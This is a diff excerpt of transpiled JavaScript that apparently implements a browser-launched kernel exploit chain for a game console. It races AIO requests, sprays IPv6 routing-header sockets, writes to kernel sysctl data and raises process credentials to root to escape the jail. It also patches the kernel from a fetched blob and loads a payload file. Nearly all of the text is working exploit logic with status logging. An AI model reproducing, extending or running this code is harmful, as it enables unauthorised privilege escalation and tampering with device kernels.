                 _context0.n = 175;
                 break;
               }
-              _context0.p = 169;
-              _context0.n = 170;
-              return fetch(PAYLOAD_FILE);
-            case 170:
-              _r = _context0.v;
-              if (!_r.ok) {
-                _context0.n = 172;
+              return _context0.a(3, 177);
+            case 175:
+              if (!(kpatchBlob[i2 + 6] !== 235)) {
+                _context0.n = 176;
                 break;
               }
-              _t23 = Uint8Array;
-              _context0.n = 171;
-              return _r.arrayBuffer();
-            case 171:
-              _t24 = _context0.v;
-              payloadBlob = new _t23(_t24);
-            case 172:
+              return _context0.a(3, 177);
+            case 176:
+              SITES.push((kpatchBlob[i2 + 2] | kpatchBlob[i2 + 3] << 8 | kpatchBlob[i2 + 4] << 16 | kpatchBlob[i2 + 5] << 24) >>> 0);
+            case 177:
+              i2++;
               _context0.n = 174;
               break;
-            case 173:
-              _context0.p = 173;
-              _t25 = _context0.v;
-              mark("PAYLOAD-FETCH-THREW", _t25 && _t25.message || String(_t25));
-            case 174:
+            case 178:
+              mark("KPATCH-BLOB", "file=" + KPATCH_FILE + " bytes=" + (kpatchBlob ? kpatchBlob.length : 0) + " sites=" + SITES.length);
+            case 179:
+              if (!DO_PAYLOAD) {
+                _context0.n = 186;
+                break;
+              }
+              _context0.p = 180;
+              _context0.n = 181;
+              return fetch(PAYLOAD_FILE);
+            case 181:
+              _r2 = _context0.v;
+              if (!_r2.ok) {
+                _context0.n = 183;
+                break;
+              }
+              _t25 = Uint8Array;
+              _context0.n = 182;
+              return _r2.arrayBuffer();
+            case 182:
+              _t26 = _context0.v;
+              payloadBlob = new _t25(_t26);
+            case 183:
+              _context0.n = 185;
+              break;
+            case 184:
+              _context0.p = 184;
+              _t27 = _context0.v;
+              mark("PAYLOAD-FETCH-THREW", _t27 && _t27.message || String(_t27));
+            case 185:
               mark("PAYLOAD-BLOB", "file=" + PAYLOAD_FILE + " bytes=" + (payloadBlob ? payloadBlob.length : 0) + " head=" + (payloadBlob ? payloadBlob[0] === 233 ? "e9-ok" : "NOT-e9" : "none"));
-            case 175:
+            case 186:
               if (DO_JB) {
                 P_UCRED = 64, P_FD = 72, TD_PROC = 8;
                 CR_UID = 4, CR_RUID = 8, CR_SVUID = 12, CR_NGROUPS = 16;
@@ -18218,7 +18295,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                         pab = new ArrayBuffer(pth.length + 1);
                         keepAlive2.push(pab);
                         pu8 = new Uint8Array(pab);
-                        for (_i55 = 0; _i55 < pth.length; _i55++) pu8[_i55] = pth.charCodeAt(_i55);
+                        for (_i56 = 0; _i56 < pth.length; _i56++) pu8[_i56] = pth.charCodeAt(_i56);
                         _fd9 = callAddr(stOpen, [bufAddr(pab), 0, 0]).i32;
                         before.push(pth + "=" + _fd9);
                         if (_fd9 >= 0) sc2(SYS.close, _fd9);
@@ -18303,8 +18380,8 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                   rbRdir = F.getBInt(FD_RDIR);
                   after2 = [];
                   escaped = false;
-                  if (stOpen) for (_i56 = 0; _i56 < probePaths.length; _i56++) {
-                    _pth = probePaths[_i56];
+                  if (stOpen) for (_i57 = 0; _i57 < probePaths.length; _i57++) {
+                    _pth = probePaths[_i57];
                     _pab = new ArrayBuffer(_pth.length + 1);
                     keepAlive2.push(_pab);
                     _pu = new Uint8Array(_pab);
@@ -18313,7 +18390,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                     after2.push(_pth + "=" + _fd0);
                     if (_fd0 >= 0) {
                       sc2(SYS.close, _fd0);
-                      if (before[_i56] && before[_i56].indexOf("=-") > 0) escaped = true;
+                      if (before[_i57] && before[_i57].indexOf("=-") > 0) escaped = true;
                     }
                   }
                   jbDone = uidNow2 === 0 && rbUid === 0 && sameI64(rbPrison, prison0) && sameI64(rbRdir, rootvn);
@@ -18465,7 +18542,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               }
               mark("EG-VERDICT", "fw=" + fwKey + " kernel_base=" + KBASE + " jailbroken=" + (jbDone ? 1 : 0) + " kpatched=" + (kpDone ? 1 : 0) + " payload_running=" + (plDone ? 1 : 0) + " armings=" + armCount + " jb_restored=" + (jbRestored ? 1 : 0) + "  (.data/.text/caps need a reboot; the refcounted handles do not)");
               allDone = true;
-            case 176:
+            case 187:
               capsBack = CAPS_RESTORE && capsWrote > 0 ? 256 - capsWrote & 255 : 0;
               mf3 = multiFire([{
                 kind: "sweep",
@@ -18478,61 +18555,61 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 n: capsBack
               }], "oid+0x54+caps-restore");
               if (!(mf3 === null)) {
-                _context0.n = 177;
+                _context0.n = 188;
                 break;
               }
               return _context0.a(2);
-            case 177:
+            case 188:
               ran2 = mf3[0];
               mark("KF-RAN", "oid+0x54=" + (ran2.b < 0 ? "NO-MATCH" : "0x" + ran2.b.toString(16)) + " cands=" + ran2.n + " want=0x1");
               check("KF-UNHIDE-LANDED", ran2.b === 1 && ran2.n === 1, "oid+0x54=" + ran2.b + " (1 => sysctl_root passed the visibility check, so the .data write at kern.file oid+0x50 landed)");
               xfData = null, xfFile = null, kfSeen = 0;
               if (!(got && got.rv === 0 && got.len >= 80)) {
-                _context0.n = 184;
+                _context0.n = 195;
                 break;
               }
               n = Math.min(got.len, KF_BYTES) / 80 | 0;
-              _i57 = 0;
-            case 178:
-              if (!(_i57 < n)) {
-                _context0.n = 183;
+              _i58 = 0;
+            case 189:
+              if (!(_i58 < n)) {
+                _context0.n = 194;
                 break;
               }
-              _o0 = _i57 * 80;
+              _o0 = _i58 * 80;
               kfSeen++;
               if (!(kfDv.getUint32(_o0 + 0, true) !== 80)) {
-                _context0.n = 179;
+                _context0.n = 190;
                 break;
               }
-              return _context0.a(3, 182);
-            case 179:
+              return _context0.a(3, 193);
+            case 190:
               if (!(kfDv.getInt32(_o0 + 8, true) !== pid)) {
-                _context0.n = 180;
+                _context0.n = 191;
                 break;
               }
-              return _context0.a(3, 182);
-            case 180:
+              return _context0.a(3, 193);
+            case 191:
               if (!(kfDv.getInt32(_o0 + 16, true) !== kfSock)) {
-                _context0.n = 181;
+                _context0.n = 192;
                 break;
               }
-              return _context0.a(3, 182);
-            case 181:
+              return _context0.a(3, 193);
+            case 192:
               xfFile = new int64(kfDv.getUint32(_o0 + 24, true), kfDv.getUint32(_o0 + 28, true));
               xfData = new int64(kfDv.getUint32(_o0 + 56, true), kfDv.getUint32(_o0 + 60, true));
-              return _context0.a(3, 183);
-            case 182:
-              _i57++;
-              _context0.n = 178;
+              return _context0.a(3, 194);
+            case 193:
+              _i58++;
+              _context0.n = 189;
               break;
-            case 183:
+            case 194:
               mark("KF-SCAN", "entries=" + n + " seen=" + kfSeen + " pid=" + pid + " fd=" + kfSock + " xf_file=" + xfFile + " xf_data=" + xfData);
               check("KF-SOCKET-NAMED", !!xfData, "xf_data=" + xfData);
-              _context0.n = 185;
+              _context0.n = 196;
               break;
-            case 184:
+            case 195:
               mark("KF-SCAN", "skipped rv=" + after.rv + " errno=" + after.err + " reason=caps_gate_still_closed_as_predicted");
-            case 185:
+            case 196:
               mark("KF-VERDICT", "fw=" + fwKey + " kernel_base=" + KBASE + " anchor_confirmed=" + (on.v === KERN_FILE_NUM ? 1 : 0) + " unhide_landed=" + (ran2.b === 1 ? 1 : 0) + " sysctl_rv=" + after.rv + " errno=" + after.err + " xf_data=" + (xfData ? xfData : "none") + " armings=" + armCount + " next=set_cr_sceCaps_bit62_ucred+0x64_bit30");
               mark("KF-DATA-LEFT-DIRTY", "oid+0x50 left nonzero and oid+0x51..0x54 perturbed by the sweep -- .data is reloaded from the boot image, so REBOOT clears it. No restore attempted on purpose.");
               nodes = 256 + capsWrote + (CAPS_RESTORE && capsWrote > 0 ? 256 - capsWrote : 0);
@@ -18541,8 +18618,8 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               reapNow("final a=" + armCount);
               setNode0(0, N0SINK);
               renew = 0;
-              for (_i58 = 0, _POOL = POOL; _i58 < _POOL.length; _i58++) {
-                _fd1 = _POOL[_i58];
+              for (_i59 = 0, _POOL = POOL; _i59 < _POOL.length; _i59++) {
+                _fd1 = _POOL[_i59];
                 if (sc2(SYS.setsockopt, _fd1, IPPROTO_IPV62, IPV6_RTHDR2, pAd, RTH_SIZE).i32 === 0) renew++;
               }
               mark("PR-NEUTRALISE", "next=0 on " + renew + "/" + POOL.length + "  armings_left_dangling=" + armCount + "  (workers deliberately NOT terminated: their td_proc is corrupt and terminate() would make them syscall)");
@@ -18563,51 +18640,51 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               }
               mark("PR-GATE", "poll=" + drGatePoll + " ok=" + (drGate ? 1 : 0) + " st=[" + drGateSt + "] rule=every_race_id_terminal_or_gone");
               if (drGate) {
-                _context0.n = 186;
+                _context0.n = 197;
                 break;
               }
               mark("PR-DRAIN-SKIPPED", "a race request is still live -- workers NOT released");
-              _context0.n = 190;
+              _context0.n = 201;
               break;
-            case 186:
+            case 197:
               drWr = sc2(SYS.write, bsp1, bufAddr(drWbAb), NBLOCK * 64).i32;
               drSpins = 0;
               drDone = 0;
-            case 187:
+            case 198:
               if (!(drSpins < 200)) {
-                _context0.n = 189;
+                _context0.n = 200;
                 break;
               }
               sc2(SYS.aio_multi_poll, drBidAd, NBLOCK, drStAd);
               drDone = 0;
               for (_k24 = 0; _k24 < NBLOCK; _k24++) if ((drStDv.getUint32(_k24 * 4, true) & 65535) >= 3) drDone++;
               if (!(drDone === NBLOCK)) {
-                _context0.n = 188;
+                _context0.n = 199;
                 break;
               }
-              return _context0.a(3, 189);
-            case 188:
+              return _context0.a(3, 200);
+            case 199:
               drSpins++;
-              _context0.n = 187;
+              _context0.n = 198;
               break;
-            case 189:
+            case 200:
               drSt = "";
               for (_k25 = 0; _k25 < NBLOCK; _k25++) drSt += (_k25 ? "," : "") + (drStDv.getUint32(_k25 * 4, true) >>> 0).toString(16);
               drDel = sc2(SYS.aio_multi_delete, drBidAd, NBLOCK, drStAd).i32;
               mark("PR-DRAIN", "wr=" + drWr + " done=" + drDone + "/" + NBLOCK + " spins=" + drSpins + " st=[" + drSt + "] del=" + drDel);
-            case 190:
-              _context0.n = 192;
+            case 201:
+              _context0.n = 203;
               break;
-            case 191:
-              _context0.p = 191;
-              _t26 = _context0.v;
-              mark("THREW", _t26 && _t26.message ? _t26.message : String(_t26));
+            case 202:
+              _context0.p = 202;
+              _t28 = _context0.v;
+              mark("THREW", _t28 && _t28.message ? _t28.message : String(_t28));
               state("threw", "bad");
               try {
                 notify("Erreur", "La chaine a leve une exception. Rien de plus ne sera tente.", "bad", 9e3);
               } catch (eR) {}
-            case 192:
-              _context0.p = 192;
+            case 203:
+              _context0.p = 203;
               try {
                 if (jbRestoreHook) jbRestoreHook("finally");
               } catch (e5) {
@@ -18650,15 +18727,17 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 if (typeof A !== "undefined" && A) A.busy = 0;
               } catch (e) {}
               try {} catch (eA) {}
-              mark("PROOF-SUMMARY-FINAL", "pass=" + passCount + " fail=" + failCount + (allDone ? "" : "  INCOMPLETE"));
+              if (!refused) {
+                mark("PROOF-SUMMARY-FINAL", "pass=" + passCount + " fail=" + failCount + (allDone ? "" : "  INCOMPLETE"));
+              }
               try {
                 if (!refused) finishUI(payloadRunning);
               } catch (eUI) {}
-              return _context0.f(192);
-            case 193:
+              return _context0.f(203);
+            case 204:
               return _context0.a(2);
           }
-        }, _callee0, null, [[169, 173], [157, 161], [92, 97, 98, 99], [63, 69], [60, 72], [52, 57], [47, 50], [12,, 14, 15], [1, 191, 192, 193]]);
+        }, _callee0, null, [[180, 184], [168, 172], [103, 108, 109, 110], [74, 80], [71, 83], [63, 68], [54, 56], [52, 61], [47, 50], [12,, 14, 15], [1, 202, 203, 204]]);
       }))();
     }
   });
